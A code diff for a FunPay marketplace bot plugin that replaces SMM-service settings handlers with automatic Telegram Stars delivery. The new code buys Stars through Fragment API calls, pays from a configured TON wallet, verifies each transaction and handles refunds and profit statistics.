-    def add_service(call: types.CallbackQuery):
-
-        msg_ = bot.edit_message_text("Введите номер нового сервиса (число):", call.message.chat.id,
-                                     call.message.message_id)
-        bot.register_next_step_handler(msg_, process_add_service)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "delete_service")
-    def delete_service(call: types.CallbackQuery):
-
-        msg_ = bot.edit_message_text("Введите номер сервиса для удаления:", call.message.chat.id,
-                                     call.message.message_id)
-        bot.register_next_step_handler(msg_, process_delete_service)
-
-    def process_add_service(message: types.Message):
-
-        try:
-            srv_num = int(message.text.strip())
-            if srv_num < 1:
-                raise ValueError
-        except ValueError:
-            bot.send_message(message.chat.id, "❌ Ошибка: Номер сервиса должен быть положительным числом.")
-            return
-
-        cfg = load_config()
-        if str(srv_num) in cfg["services"]:
-            bot.send_message(message.chat.id, f"❌ Сервис #{srv_num} уже существует.")
-            return
-
-        cfg["services"][str(srv_num)] = {
-            "api_url": "https://example.com/api/v2",
-            "api_key": "YOUR_API_KEY"
+def update_stats(success: bool, quantity: int, amount_rub: float = None, spent_ton: float = None, ton_rate: float = None, profit: float = None):
+    date_str = datetime.datetime.now().strftime("%Y-%m-%d")
+    if date_str not in stats_data:
+        stats_data[date_str] = {
+            "successful_transactions": 0,
+            "unsuccessful_transactions": 0,
+            "quantities_sold": {},
+            "transactions": [],
+            "total_profit": 0.0,
+            "total_revenue": 0.0,
+            "total_cost": 0.0
         }
-        save_config(cfg)
-        kb_ = InlineKeyboardMarkup()
-        kb_.add(InlineKeyboardButton("🔙 К настройкам API", callback_data="api_settings"))
-        bot.send_message(message.chat.id, f"✅ Сервис #{srv_num} добавлен. Настройте его URL и ключ.", reply_markup=kb_)
+    if success:
+        stats_data[date_str]["successful_transactions"] += 1
+    else:
+        stats_data[date_str]["unsuccessful_transactions"] += 1
+    q_str = str(quantity)
+    if q_str not in stats_data[date_str]["quantities_sold"]:
+        stats_data[date_str]["quantities_sold"][q_str] = 0
+    stats_data[date_str]["quantities_sold"][q_str] += 1
+    now_time = datetime.datetime.now().strftime("%H:%M:%S")
+    
+    transaction_data = {
+        "time": now_time,
+        "quantity": quantity,
+        "status": "success" if success else "fail",
+        "profit": profit if profit is not None else 0.0
+    }
+    
+    if success and amount_rub is not None and spent_ton is not None and ton_rate is not None and profit is not None:
+        cost_rub = spent_ton * ton_rate
+        transaction_data.update({
+            "amount_rub": amount_rub,
+            "spent_ton": spent_ton,
+            "ton_rate": ton_rate,
+            "revenue": amount_rub,
+            "cost": cost_rub,
+            "profit": profit
+        })
+        stats_data[date_str]["total_profit"] += profit
+        stats_data[date_str]["total_revenue"] += amount_rub
+        stats_data[date_str]["total_cost"] += cost_rub
+    
+    stats_data[date_str]["transactions"].append(transaction_data)
+    save_stats(stats_data)
 
-    def process_delete_service(message: types.Message):
 
+def get_account_info(address: str, api_token: str) -> dict:
+    url = f"https://tonapi.io/v2/accounts/{address}"
+    headers = {"Authorization": f"Bearer {api_token}"}
+    response = requests.get(url, headers=headers)
+    response.raise_for_status()
+    return response.json()
+
+
+async def check_wallet_balance() -> float:
+    client = TonapiClient(api_key=API_KEY, is_testnet=IS_TESTNET)
+    wallet, public_key, private_key, mnemonic = WalletV4R2.from_mnemonic(
+        client, MNEMONIC
+    )
+    account_info = get_account_info(ADDRESS, API_KEY)
+    raw_balance = int(account_info.get("balance", 0))
+    balance_ton = raw_balance / 1e9
+    return balance_ton
+
+
+async def send_ton_transaction(
+    amount: float, comment: str
+) -> Tuple[Optional[str], Optional[str], Optional[str]]:
+    client = TonapiClient(api_key=API_KEY, is_testnet=IS_TESTNET)
+    wallet, public_key, private_key, mnemonic = WalletV4R2.from_mnemonic(
+        client, MNEMONIC
+    )
+    balance_ton = await check_wallet_balance()
+    if balance_ton < amount:
+        error_msg = f"Недостаточно средств на кошельке. Требуется: {amount} TON, доступно: {balance_ton} TON."
+        logger.warning(error_msg)
+        return None, None, error_msg
+
+    async def send_transaction_task():
         try:
-            srv_num = int(message.text.strip())
-        except ValueError:
-            bot.send_message(message.chat.id, "❌ Ошибка: Номер сервиса должен быть числом.")
-            return
+            tx_hash = await wallet.transfer(
+                destination=DESTINATION_ADDRESS,
+                amount=amount,
+                body=comment,
+            )
+            logger.info(f"Успешно переведено {amount} TON! TX Hash: {tx_hash}")
+            await asyncio.sleep(random.randint(2, 10))
+            logger.debug(
+                f"Ссылка Tonviewer: https://tonviewer.com/transaction/{tx_hash}"
+            )
+            ref_id = comment.split("Ref#")[-1].strip()
+            return tx_hash, ref_id, None
+        except Exception as e:
+            error_msg = f"Ошибка при отправке транзакции: {e}"
+            logger.error(error_msg)
+            return None, None, error_msg
 
-        cfg = load_config()
-        if str(srv_num) not in cfg["services"]:
-            bot.send_message(message.chat.id, f"❌ Сервис #{srv_num} не существует.")
-            return
+    task = asyncio.create_task(send_transaction_task())
+    result = await task
+    return result
 
-        del cfg["services"][str(srv_num)]
-        save_config(cfg)
-        kb_ = InlineKeyboardMarkup()
-        kb_.add(InlineKeyboardButton("🔙 К настройкам API", callback_data="api_settings"))
-        bot.send_message(message.chat.id, f"✅ Сервис #{srv_num} удален.", reply_markup=kb_)
 
-    @bot.callback_query_handler(func=lambda call: call.data == "set_notification_chat_id")
-    def set_notification_chat_id(call: types.CallbackQuery):
-
-        msg_ = bot.edit_message_text(
-            f"Введите Chat ID для уведомлений (например, -1001234567890 для группы или ваш ID, ваш id: {call.message.chat.id}):",
-            call.message.chat.id, call.message.message_id)
-        bot.register_next_step_handler(msg_, process_notification_chat_id)
-
-    def process_notification_chat_id(message: types.Message):
-
+async def main_async(
+    username: str, quantity: int
+) -> Tuple[Optional[str], Optional[str], int, float, Optional[str]]:
+    if quantity not in ALLOWED_QUANTITIES:
+        error_msg = f"Недопустимое количество Stars: {quantity}."
+        logger.error(error_msg)
+        return None, None, quantity, 0, error_msg
+    clean_username = remove_at_symbol(username)
+    logger.debug(f"Очистенный username: {clean_username}")
+    payload_search = {
+        "query": clean_username,
+        "quantity": quantity,
+        "method": "searchStarsRecipient",
+    }
+    logger.debug(f"Payload для поиска recipient: {payload_search}")
+    try:
+        response_search = requests.post(url, headers=headers, data=payload_search)
+        response_search.raise_for_status()
+        logger.debug(f"Ответ сервера (поиск recipient): {response_search.text}")
+        if not response_search.text:
+            error_msg = "Пустой ответ от сервера Fragment при поиске recipient."
+            logger.error(error_msg)
+            return None, None, quantity, 0, error_msg
         try:
-            new_chat_id = int(message.text.strip())
-            cfg = load_config()
-            cfg["notification_chat_id"] = new_chat_id
-            save_config(cfg)
-            kb_ = InlineKeyboardMarkup()
-            kb_.add(InlineKeyboardButton("🔙 К настройкам", callback_data="return_to_settings"))
-            bot.send_message(message.chat.id, f"✅ Chat ID для уведомлений установлен: {new_chat_id}", reply_markup=kb_)
-        except ValueError:
-            bot.send_message(message.chat.id, "❌ Ошибка: Введите корректный Chat ID (целое число).")
+            text_search = response_search.json()
+        except json.JSONDecodeError as e:
+            error_msg = f"Не удалось декодировать JSON: {e}. Ответ сервера: {response_search.text}"
+            logger.error(error_msg)
+            return None, None, quantity, 0, error_msg
+        logger.debug(f"JSON поиска recipient: {text_search}")
+    except requests.RequestException as e:
+        error_msg = f"Ошибка при запросе поиска recipient: {e}"
+        logger.error(error_msg)
+        return None, None, quantity, 0, error_msg
+    if text_search.get("ok") is True:
+        recipient = text_search.get("found", {}).get("recipient")
+        if not recipient:
+            error_msg = f"Recipient не найден в ответе: {text_search}"
+            logger.error(error_msg)
+            return None, None, quantity, 0, error_msg
+    else:
+        error_detail = text_search.get(
+            "error", "Неизвестная ошибка при поиске recipient."
+        )
+        error_msg = f"Ошибка при поиске recipient: {error_detail}"
+        logger.error(error_msg)
+        return None, None, quantity, 0, error_msg
+    payload_init = {
+        "recipient": recipient,
+        "quantity": quantity,
+        "method": "initBuyStarsRequest",
+    }
+    logger.debug(f"Payload для инициализации покупки: {payload_init}")
+    try:
+        response_init = requests.post(url, headers=headers, data=payload_init)
+        response_init.raise_for_status()
+        logger.debug(f"Ответ сервера (инициализация покупки): {response_init.text}")
+        if not response_init.text:
+            error_msg = "Пустой ответ от сервера Fragment при инициализации покупки."
+            logger.error(error_msg)
+            return None, None, quantity, 0, error_msg
+        try:
+            text_init = response_init.json()
+        except json.JSONDecodeError as e:
+            error_msg = f"Не удалось декодировать JSON: {e}. Ответ сервера: {response_init.text}"
+            logger.error(error_msg)
+            return None, None, quantity, 0, error_msg
+        logger.debug(f"JSON инициализации покупки: {text_init}")
+    except requests.RequestException as e:
+        error_msg = f"Ошибка при инициализации покупки Stars: {e}"
+        logger.error(error_msg)
+        return None, None, quantity, 0, error_msg
+    req_id = text_init.get("req_id")
+    try:
+        AMOUNT = float(text_init.get("amount", 0))
+        logger.debug(f"Требуемая сумма: {AMOUNT} TON")
+    except (TypeError, ValueError):
+        AMOUNT = 0
+        logger.error("Не удалось конвертировать 'amount' в float.")
+    if not req_id or AMOUNT == 0:
+        error_msg = f"Не удалось получить req_id или amount: {text_init}"
+        logger.error(error_msg)
+        return None, None, quantity, 0, error_msg
+    payload_link = {
+        "account": '{"address":"0:adc5b49f73e4796ecc3c290ad0d89f87fa552b515d173d5295469df9612c24a","chain":"-239","walletStateInit":"te6ccgECFgEAAwQAAgE0AQIBFP8A9KQT9LzyyAsDAFEAAAAAKamjF5hE%2BFriD8Ufe710n9USsAZBzBxLOlXNYCYDiPBRvJZXQAIBIAQFAgFIBgcE%2BPKDCNcYINMf0x%2FT%2F%2FQE0VFDuvKhUVG68qIF%2BQFUEGT5EPKj%2BAAkpMjLH1JAyx9SMMv%2FUhD0AMntVPgPAdMHIcAAn2xRkyDXSpbTB9QC%2BwDoMOAhwAHjACHAAuMAAcADkTDjDQOkyMsfEssfy%2F8SExQVAubQAdDTAyFxsJJfBOAi10nBIJJfBOAC0x8hghBwbHVnvSKCEGRzdHK9sJJfBeAD%2BkAwIPpEAcjKB8v%2FydDtRNCBAUDXIfQEMFyBAQj0Cm%2BhMbOSXwfgBdM%2FyCWCEHBsdWe6kjgw4w0DghBkc3RyupJfBuMNCAkCASAKCwB4AfoA9AQw%2BCdvIjBQCqEhvvLgUIIQcGx1Z4MesXCAGFAEywUmzxZY%2BgIZ9ADLaRfLH1Jgyz8gyYBA%2BwAGAIpQBIEBCPRZMO1E0IEBQNcgyAHPFvQAye1UAXKwjiOCEGRzdHKDHrFwgBhQBcsFUAPPFiP6AhPLassfyz%2FJgED7AJJfA%2BICASAMDQBZvSQrb2omhAgKBrkPoCGEcNQICEekk30pkQzmkD6f%2BYN4EoAbeBAUiYcVnzGEAgFYDg8AEbjJftRNDXCx%2BAA9sp37UTQgQFA1yH0BDACyMoHy%2F%2FJ0AGBAQj0Cm%2BhMYAIBIBARABmtznaiaEAga5Drhf%2FAABmvHfaiaEAQa5DrhY%2FAAG7SB%2FoA1NQi%2BQAFyMoHFcv%2FydB3dIAYyMsFywIizxZQBfoCFMtrEszMyXP7AMhAFIEBCPRR8qcCAHCBAQjXGPoA0z%2FIVCBHgQEI9FHyp4IQbm90ZXB0gBjIywXLAlAGzxZQBPoCE8tqEssfyz%2FJc%2FsAAgBsgQEI1xj6ANM%2FMFIkgQEI9Fnyp4IQZHN0cnB0gBjIywXLAlAFzxZQA%2FoCE8tqyx8Syz%2FJc%2FsAAAr0AMntVA%3D%3D"}',
+        "device": '{"platform":"android","appName":"Tonkeeper","appVersion":"5.0.18","maxProtocolVersion":2,"features":["SendTransaction",{"name":"SendTransaction","maxMessages":4}]}',
+        "transaction": "1",
+        "id": req_id,
+        "show_sender": "0",
+        "method": "getBuyStarsLink",
+    }
+    logger.debug(f"Payload для получения ссылки на покупку: {payload_link}")
+    try:
+        response_link = requests.post(url, headers=headers, data=payload_link)
+        response_link.raise_for_status()
+        logger.debug(
+            f"Ответ сервера (получение ссылки на покупку): {response_link.text}"
+        )
+        if not response_link.text:
+            error_msg = (
+                "Пустой ответ от сервера Fragment при получении ссылки на покупку."
+            )
+            logger.error(error_msg)
+            return None, None, quantity, 0, error_msg
+        try:
+            text_link = response_link.json()
+        except json.JSONDecodeError as e:
+            error_msg = f"Не удалось декодировать JSON: {e}. Ответ сервера: {response_link.text}"
+            logger.error(error_msg)
+            return None, None, quantity, 0, error_msg
+        logger.debug(f"JSON получения ссылки на покупку: {text_link}")
+    except requests.RequestException as e:
+        error_msg = f"Ошибка при получении ссылки на покупку Stars: {e}"
+        logger.error(error_msg)
+        return None, None, quantity, 0, error_msg
+    if text_link.get("ok") is True:
+        transaction_messages = text_link.get("transaction", {}).get("messages", [])
+        logger.debug(f"Сообщения транзакции: {transaction_messages}")
+        if not transaction_messages:
+            error_msg = f"Сообщения транзакции не найдены: {text_link}"
+            logger.error(error_msg)
+            return None, None, quantity, 0, error_msg
+        payload_transaction = transaction_messages[0].get("payload")
+        logger.debug(f"Payload транзакции: {payload_transaction}")
+        if not payload_transaction:
+            error_msg = f"Payload сообщения транзакции не найден: {text_link}"
+            logger.error(error_msg)
+            return None, None, quantity, 0, error_msg
+        try:
+            decoded_payload = decoder(payload_transaction)
+            ref_id = decoder2(data=decoded_payload)
+            COMMENT = f"{quantity} Telegram Stars \n\nRef#{ref_id}"
+            logger.debug(f"Комментарий для транзакции: {COMMENT}")
+        except Exception as e:
+            error_msg = f"Ошибка при обработке payload транзакции: {e}"
+            logger.error(error_msg)
+            return None, None, quantity, 0, error_msg
+    else:
+        error_detail = text_link.get(
+            "error", "Неизвестная ошибка при получении ссылки на покупку Stars."
+        )
+        error_msg = f"Ошибка при получении ссылки на покупку Stars: {error_detail}"
+        logger.error(error_msg)
+        return None, None, quantity, 0, error_msg
+    try:
+        tx_hash, ref_id, error_transaction = await send_ton_transaction(AMOUNT, COMMENT)
+        if error_transaction:
+            return None, None, quantity, AMOUNT, error_transaction
+        if not tx_hash or not ref_id:
+            error_msg = "Не удалось получить данные транзакции после отправки."
+            logger.error(error_msg)
+            return None, None, quantity, AMOUNT, error_msg
+    except Exception as e:
+        error_msg = f"Исключение при отправке транзакции: {e}"
+        logger.error(error_msg)
+        return None, None, quantity, AMOUNT, error_msg
+    return tx_hash, ref_id, quantity, AMOUNT, None
 
-    @bot.callback_query_handler(func=lambda call: call.data == "files_menu")
-    def files_menu_callback(call: types.CallbackQuery):
-        files_menu(call)
 
-    @bot.callback_query_handler(func=lambda call: call.data == "misc_settings")
-    def misc_settings_callback(call: types.CallbackQuery):
-        misc_settings(call)
-
-    @bot.callback_query_handler(func=lambda call: call.data == "links_menu")
-    def links_menu_callback(call: types.CallbackQuery):
-        links_menu(call)
-
-    c_.telegram.msg_handler(start_smm, commands=["start_smm"])
-    c_.telegram.msg_handler(stop_smm, commands=["stop_smm"])
-    c_.telegram.msg_handler(auto_smm_settings, commands=["auto_smm_settings"])
-    c_.telegram.msg_handler(auto_smm_delete, commands=["auto_smm_delete"])
+orders_info: Dict[int, List[Dict[str, Any]]] = {}
 
 
-BIND_TO_PRE_INIT = [init_commands]
-BIND_TO_NEW_MESSAGE = [auto_smm_handler]
-BIND_TO_NEW_ORDER = [auto_smm_handler]
-BIND_TO_DELETE = None
+class PaymentProcessor:
+    def __init__(self):
+        self.loop = asyncio.new_event_loop()
+        self.thread = threading.Thread(target=self.run_loop, daemon=True)
+        self.thread.start()
+        logger.debug("Поток PaymentProcessor запущен.")
+        self.task_queue = asyncio.Queue()
+        asyncio.run_coroutine_threadsafe(self.queue_worker(), self.loop)
+
+    def run_loop(self):
+        asyncio.set_event_loop(self.loop)
+        logger.debug("Асинхронный цикл PaymentProcessor запущен.")
+        self.loop.run_forever()
+
+    def enqueue_payment(
+        self,
+        c: Cardinal,
+        buyer_chat_id: int,
+        username: str,
+        stars_quantity: int,
+        orderID: str,
+        amount_rub: float
+    ):
+        task = (c, buyer_chat_id, username, stars_quantity, orderID, amount_rub)
+        position_in_queue = self.task_queue.qsize() + 1
+        asyncio.run_coroutine_threadsafe(self.task_queue.put(task), self.loop)
+        return position_in_queue
+
+    async def queue_worker(self):
+        while True:
+            task = await self.task_queue.get()
+            try:
+                c, buyer_chat_id, username, stars_quantity, orderID, amount_rub = task
+                await self.process_payment(
+                    c, buyer_chat_id, username, stars_quantity, orderID, amount_rub
+                )
+            except Exception as e:
+                logger.error(f"[queue_worker] Ошибка при обработке задачи: {e}")
+            finally:
+                self.task_queue.task_done()
+
+    async def process_payment(
+        self,
+        c: Cardinal,
+        buyer_chat_id: int,
+        username: str,
+        stars_quantity: int,
+        orderID: str,
+        amount_rub: float
+    ):
+        try:
+            if stars_quantity not in ALLOWED_QUANTITIES:
+                logger.error(f"Недопустимое количество Stars: {stars_quantity}.")
+                c.send_message(
+                    buyer_chat_id,
+                    sanitize_telegram_text(
+                        f"❌ Недопустимое количество Stars: {stars_quantity}."
+                    ),
+                )
+                return
+            tx_hash, ref_id, quantity, spent_ton, error = await main_async(
+                username, stars_quantity
+            )
+            if error:
+                update_stats(False, stars_quantity)
+                if "Не удалось декодировать JSON" in error:
+                    logger.error(f"Платёж не удался для {username}: {error}")
+                    user_orders = orders_info.get(buyer_chat_id, [])
+                    for o in user_orders:
+                        if o["orderID"] == orderID and not o.get("completed", False):
+                            o["username"] = None
+                            o["confirmed"] = False
+                            break
+                    c.send_message(
+                        buyer_chat_id,
+                        sanitize_telegram_text(
+                            "❌ Произошла ошибка при обработке вашего заказа. "
+                            "Пожалуйста, введите ваш @username снова, чтобы мы могли обработать ваш заказ."
+                        ),
+                    )
+                    return
+                if "Недостаточно средств на кошельке" in error:
+                    if config["AUTO_REFUND"]:
+                        c.send_message(
+                            buyer_chat_id,
+                            sanitize_telegram_text(
+                                "❌ На кошельке владельца недостаточно средств для выполнения транзакции, "
+                                "возвращаю Вам деньги и приношу извинения."
+                            ),
+                        )
+                        c.account.refund(orderID)
+                        c.telegram.bot.send_message(
+                            USER_ID,
+                            sanitize_telegram_text(
+                                f"Вернул пользователю: {username} деньги по причине: {error}"
+                            ),
+                        )
+                        c.update_lots_and_categories()
+                        subcategory = c.account.get_subcategory(
+                            FunPayAPI.types.SubCategoryTypes.COMMON, SUBCATEGORY_ID
+                        )
+                        my_lots = c.tg_profile.get_sorted_lots(2).get(subcategory, {})
+                        for lot_id, lot in my_lots.items():
+                            fields = c.account.get_lot_fields(lot_id)
+                            if fields:
+                                fields.active = False
+                                c.account.save_lot(fields)
+                                logger.debug(
+                                    f"Лот {lot_id} деактивирован из-за недостатка средств."
+                                )
+                                message = f"❌ Лот {lot_id} деактивирован из-за недостатка средств на кошельке:\n"
+                                c.telegram.bot.send_message(
+                                    USER_ID, sanitize_telegram_text(message)
+                                )
+                    else:
+                        c.send_message(
+                            buyer_chat_id,
+                            sanitize_telegram_text(
+                                "❌ Увы все звездочки раскупили."
+                                "Свяжитесь с продавцом для возврата средств."
+                            ),
+                        )
+                        send_error_with_inline_url(c, USER_ID, orderID, error)
+                        c.update_lots_and_categories()
+                        subcategory = c.account.get_subcategory(
+                            FunPayAPI.types.SubCategoryTypes.COMMON, SUBCATEGORY_ID
+                        )
+                        my_lots = c.tg_profile.get_sorted_lots(2).get(subcategory, {})
+                        for lot_id, lot in my_lots.items():
+                            fields = c.account.get_lot_fields(lot_id)
+                            if fields:
+                                fields.active = False
+                                c.account.save_lot(fields)
+                                logger.debug(
+                                    f"Лот {lot_id} деактивирован из-за недостатка средств."
+                                )
+                                message = f"❌ Лот {lot_id} деактивирован из-за недостатка средств на кошельке:\n"
+                                c.telegram.bot.send_message(
+                                    USER_ID, sanitize_telegram_text(message)
+                                )
+                elif "No Telegram users found" in error:
+                    c.send_message(
+                        buyer_chat_id,
+                        sanitize_telegram_text(
+                            "❌ Ваш заказ не выполнен. Попробуйте ещё раз"
+                        ),
+                    )
+                    if config["AUTO_REFUND"]:
+                        c.account.refund(orderID)
+                        c.telegram.bot.send_message(
+                            USER_ID,
+                            sanitize_telegram_text(
+                                f"Вернул пользователю: {username} деньги по причине: {error}"
+                            ),
+                        )
+                    else:
+                        send_error_with_inline_url(c, USER_ID, orderID, error)
+                else:
+                    c.send_message(
+                        buyer_chat_id,
+                        sanitize_telegram_text(
+                            "❌ Ваш заказ не выполнен. Попробуйте ещё раз"
+                        ),
+                    )
+                    if config["AUTO_REFUND"]:
+                        c.account.refund(orderID)
+                        c.telegram.bot.send_message(
+                            USER_ID,
+                            sanitize_telegram_text(
+                                f"Вернул пользователю: {username} деньги по причине: {error}"
+                            ),
+                        )
+                    else:
+                        send_error_with_inline_url(c, USER_ID, orderID, error)
+                return
+            found_success = False
+            check_error = None
+            for attempt in range(25):
+                try:
+                    with httpx.Client() as client:
+                        rq = client.get(
+                            f"https://preview.toncenter.com/api/v3/traces?msg_hash={tx_hash}&include_actions=true"
+                        )
+                    response_data = rq.json()
+
+                    for trace in response_data.get("traces", []):
+                        for action in trace.get("actions", []):
+                            success = action.get("success", False)
+                            if success:
+                                logger.info(
+                                    f"Транзакция с хешем {action['trace_external_hash']} успешна."
+                                )
+                                found_success = True
+                                break
+                        if found_success:
+                            break
+
+                    if found_success:
+                        break
+                    else:
+                        logger.warning(
+                            f"Попытка {attempt + 1}: транзакция не найдена или неуспешна."
+                        )
+                        await asyncio.sleep(5)
+                except Exception as e:
+                    logger.error(
+                        f"Ошибка при проверке транзакции (попытка {attempt + 1}): {e}"
+                    )
+                    check_error = str(e)
+                    await asyncio.sleep(5)
+            if not found_success:
+                check_error = (
+                    check_error
+                    or "Не удалось получить подтверждение транзакции после 15 попыток."
+                )
+                logger.error(check_error)
+                update_stats(False, stars_quantity)
+                if config["AUTO_REFUND"]:
+                    if (
+                        "Транзакция не найдена на TonViewer (404)" in check_error
+                        or "транзакция не найдена" in check_error.lower()
+                    ):
+                        c.send_message(
+                            buyer_chat_id,
+                            sanitize_telegram_text(
+                                "❌ Не удалось подтвердить статус транзакции (404). Возвращаю вам деньги. Извините за неудобства!"
+                            ),
+                        )
+                    else:
+                        c.send_message(
+                            buyer_chat_id,
+                            sanitize_telegram_text(
+                                "❌ Не удалось подтвердить статус транзакции. Возвращаю вам деньги. Извините за неудобства!"
+                            ),
+                        )
+                    c.account.refund(orderID)
+                    if "Недостаточно средств на кошельке" in check_error:
+                        c.update_lots_and_categories()
+                        subcategory = c.account.get_subcategory(
+                            FunPayAPI.types.SubCategoryTypes.COMMON, SUBCATEGORY_ID
+                        )
+                        my_lots = c.tg_profile.get_sorted_lots(2).get(subcategory, {})
+                        for lot_id, lot in my_lots.items():
+                            fields = c.account.get_lot_fields(lot_id)
+                            if fields:
+                                fields.active = False
+                                c.account.save_lot(fields)
+                                logger.debug(
+                                    f"Лот {lot_id} деактивирован из-за недостатка средств."
+                                )
+                                message = f"❌ Лот {lot_id} деактивирован из-за недостатка средств на кошельке:\n"
+                                c.telegram.bot.send_message(
+                                    USER_ID, sanitize_telegram_text(message)
+                                )
+                    elif "No Telegram users found" in check_error:
+                        c.telegram.bot.send_message(
+                            USER_ID,
+                            sanitize_telegram_text(
+                                f"Вернул пользователю: {username} деньги по причине: {check_error}"
+                            ),
+                        )
+                    else:
+                        c.telegram.bot.send_message(
+                            USER_ID,
+                            sanitize_telegram_text(
+                                f"Вернул пользователю: {username} деньги по причине: {check_error}"
+                            ),
+                        )
+                else:
+                    c.send_message(
+                        buyer_chat_id,
+                        sanitize_telegram_text(
+                            "❌ Не удалось подтвердить статус транзакции. Свяжитесь с продавцом для возврата средств."
+                        ),
+                    )
+                    c.telegram.bot.send_message(
+                        USER_ID,
+                        sanitize_telegram_text(
+                            f"У вас произошла ошибка с пользователем: https://funpay.com/orders/{orderID}/\n"
+                            f"Ошибка: {check_error}\nПросьба вернуть средства"
+                        ),
+                    )
+                return
+
+            logger.info(
+                f"Платёж успешен для {username}: TX Hash: {tx_hash}, Ref ID: {ref_id}, Qty: {quantity}"
+            )
+            
+            ton_rate = None
+            for _ in range(3):
+                ton_rate = get_ton_rate()
+                if ton_rate is not None:
+                    break
+                await asyncio.sleep(1)
+
+            profit = 0.0
+            if ton_rate is not None:
+                cost_rub = spent_ton * ton_rate
+                profit = amount_rub - cost_rub
+            
+            update_stats(True, stars_quantity, amount_rub, spent_ton, ton_rate, profit)
+            
+            c.send_message(
+                buyer_chat_id,
+                sanitize_telegram_text(
+                    f"""
+
+🎀💗 Успешная транзакция!💗🎀
+👤 Ваш юзер: {username}
+⭐️ Количество Звёзд: {quantity}
+🔑 Ref ID: Ref#{ref_id}
+🔗 Чек: tonviewer.com/transaction/{tx_hash}
+
+🟢⁡Заказ выполнен. Пожалуйста, зайдите в раздел «Покупки», выберите его в списке и нажмите кнопку «Подтвердить выполнение заказа»🟢
+"""
+                ),
+            )
+            if config.get("SEND_SUCCESS_NOTIFICATION", True):
+                masked_username = mask_username(username)
+                
+                fragment_found_name = None
+                orders = orders_info.get(buyer_chat_id, [])
+                for order in orders:
+                    if order["orderID"] == orderID:
+                        fragment_found_name = order.get("fragment_found_name")
+                        break
+                
+                masked_fragment_name = mask_username(fragment_found_name) if fragment_found_name else "Не определен"
+                
+                c.telegram.bot.send_message(
+                    USER_ID,
+                    sanitize_telegram_text(
+                        f"""
+🎀💗 Успешная транзакция!
+🔗 TonViewer: https://tonviewer.com/transaction/{tx_hash}
+👤 Покупатель: {masked_username}
+🔍 Fragment: {masked_fragment_name}
+⭐️ Количество Stars:  {quantity}
+🔑 Ref ID:  Ref#{ref_id}
+💸 Сумма заказа: {amount_rub} руб
+💰 Прибыль: {profit:.2f} руб
+🟢 Статус: Успешно
+"""
+                    ),
+                    parse_mode="HTML",
+                )
+            orders = orders_info.get(buyer_chat_id, [])
+            for order in orders:
+                if order["orderID"] == orderID and not order.get("completed", False):
+                    order["completed"] = True
+                    break
+
+        except Exception as e:
+            logger.error(f"Ошибка при обработке платежа для {username}: {e}")
+            try:
+                c.send_message(
+                    buyer_chat_id,
+                    sanitize_telegram_text(
+                        f"❌ Ваш заказ не выполнен. Причина: {str(e)}."
+                    ),
+                )
+            except Exception as send_error:
+                logger.error(
+                    f"Не удалось отправить сообщение об ошибке пользователю {buyer_chat_id}: {send_error}"
+                )
 
 
-def start_order_checking_if_needed(c: Cardinal):
-    if RUNNING:
-        start_order_checking(c)
+payment_processor = PaymentProcessor()
 
 
-def send_order_started_notification(c: Cardinal, order_id_funpay: str, twiboost_id: int, link: str, api_url: str,
-                                    api_key: str, lot_price: float, real_amount: int):
-    """
-    Отправляет уведомление о начале заказа с информацией о чистой прибыли
-    """
-    cfg = load_config()
-    notification_chat_id = cfg.get("notification_chat_id")
-    if not notification_chat_id:
-        logger.warning("Notification chat_id не задан в конфигурации.")
+class PluginFilter(logging.Filter):
+    def filter(self, record):
+        return record.name == "FPC.autostars"
+
+
+file_handler = logging.FileHandler("auto.log")
+file_handler.setLevel(logging.DEBUG)
+file_handler.addFilter(PluginFilter())
+formatter = logging.Formatter("%(asctime)s - %(name)s - %(levelname)s - %(message)s")
+file_handler.setFormatter(formatter)
+logger.addHandler(file_handler)
+stream_handler = logging.StreamHandler()
+stream_handler.setLevel(logging.DEBUG)
+stream_handler.setFormatter(formatter)
+logger.addHandler(stream_handler)
+
+LOGGER_PREFIX = "[AutoStars]"
+UPDATE = """
+Транзакции теперь проверяются иначе! Без парсинга, а запросом на api.
+"""
+
+RUNNING = True
+chat_id = None
+
+
+def handle_new_order_stars(c: Cardinal, e: NewOrderEvent, *args):
+    global RUNNING, chat_id, orders_info
+    if not RUNNING:
+        return
+    OrderID = e.order.id
+    buyer_chat_id_e = e.order.buyer_id
+    match = re.search(
+        r"(\d+)\s*(Stars?|Звёзд|Звезд|🌟)", e.order.description, re.IGNORECASE
+    )
+    if match:
+        stars_count = int(match.group(1))
+        if stars_count not in ALLOWED_QUANTITIES:
+            return
+        if e.order.amount >= 1:
+            total_stars = stars_count * e.order.amount
+            c.send_message(
+                buyer_chat_id_e,
+                sanitize_telegram_text(
+                    f"Вы приобрели {e.order.amount} лотов, общее количество Stars: {total_stars}."
+                ),
+            )
+            delivery_info = f"Автовыдача {total_stars} Stars активирована."
+            notification_text = f"""
+💰 <b>Новый заказ:</b> <code>{e.order.description}</code>
+
+<b>🙍‍♂️ Покупатель:</b>  <code>{e.order.buyer_username}</code>
+<b>💵 Сумма:</b>  <code>{e.order.price} {e.order.currency}</code>
+<b>📇 ID:</b> <code>#{e.order.id}</code>
+
+<i>{delivery_info}</i>
+"""
+            try:
+                buyer_chat = c.account.get_chat_by_name(e.order.buyer_username, True)
+                if buyer_chat is None:
+                    raise AttributeError
+                buyer_chat_id = buyer_chat.id
+            except AttributeError:
+                return
+            c.send_message(
+                buyer_chat_id,
+                sanitize_telegram_text(
+                    f"⭐✨ Спасибо за заказ на {total_stars} Звезд! ⭐✨\n\n"
+                    "1️⃣ Укажите ваш @username на который нужно перечислить звезды!\n"
+                    "⭐ Без корректно установленного @username мы не сможем пополнить ваш баланс звезды! ⭐\n"
+                    "Убедитесь, что он у вас задан в настройках Telegram (Настройки → Изменить профиль)!\n\n"
+                ),
+            )
+            if buyer_chat_id not in orders_info:
+                orders_info[buyer_chat_id] = []
+            orders_info[buyer_chat_id].append(
+                {
+                    "username": None,
+                    "confirmed": False,
+                    "completed": False,
+                    "orderID": OrderID,
+                    "stars_count": total_stars,
+                    "amount_rub": e.order.price
+                }
+            )
+        else:
+            c.send_message(
+                buyer_chat_id_e, sanitize_telegram_text(f"Заказ на {stars_count} Stars")
+            )
+
+
+def handle_new_message_text(c: Cardinal, e: NewMessageEvent, *args):
+    global RUNNING, chat_id, orders_info
+    if not RUNNING:
+        return
+    buyer_chat_id = e.message.chat_id
+    my_user = c.account.username
+    my_id = c.account.id
+
+    if buyer_chat_id == my_id:
+        return
+    if e.message.text.strip().lower().startswith("!status"):
+        handle_status_command(c, e)
+        return
